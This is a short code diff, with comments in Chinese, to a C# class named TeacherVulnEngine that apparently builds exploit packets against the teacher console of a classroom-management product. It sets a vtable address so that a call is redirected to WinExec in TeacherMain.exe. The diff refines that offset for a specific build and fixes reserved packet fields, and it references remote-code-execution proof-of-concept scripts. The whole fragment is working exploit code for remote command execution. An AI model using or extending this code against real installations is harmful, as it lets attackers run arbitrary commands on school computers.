@@ -19,7 +19,9 @@ public class TeacherVulnEngine
     // ---- 版本参数（docs/protocol.md:77）----
     public const int Port2016 = 4705;
     public const int Port2021 = 4988;
-    public const uint VTable2016 = 0x667310;   // TeacherMain.exe WinExec IAT 项 0x66731c − 0xc（析构槽=无害 lstrlenA）
+    // 实测：实装 2.07.0.13488 的 TeacherMain.exe（6,308,640 B）导入表 lstrlenA=0x667310、WinExec=0x66731c，
+    // 故 V=WinExec IAT−0xc=0x667310（+0 槽=无害 lstrlenA）。注意仓库里 7,080,448 B 的样本是另一构建，IAT 不同。
+    public const uint VTable2016 = 0x667310;
     public const uint VTable2021 = 0x6b8344;   // 2021 版对应固定值（未实测）
 
     // ---- remote_batch_rce.py / mythware_poc.py 常数 ----
@@ -121,7 +123,9 @@ public class TeacherVulnEngine
         WriteU32(pkt, 0x08, BlockLenField);
         guid.CopyTo(pkt, 0x0C);
         WriteU32(pkt, 0x1C, type);                    // 1=数据块 / 3=只创建事务
+        WriteU32(pkt, 0x20, 0);                       // 保留，PoC/protocol.md 固定 0（不能留 'A'）
         JiYuPacket.IpBytes(TeacherIp).CopyTo(pkt, 0x24);  // 教师本机 IP（点分 4 字节）
+        WriteU32(pkt, 0x28, 0);                       // 保留，PoC/protocol.md 固定 0
         WriteU32(pkt, 0x2C, totalSize);
         WriteU32(pkt, 0x30, index);
         WriteU32(pkt, 0x34, 0);                       // seq 恒 0
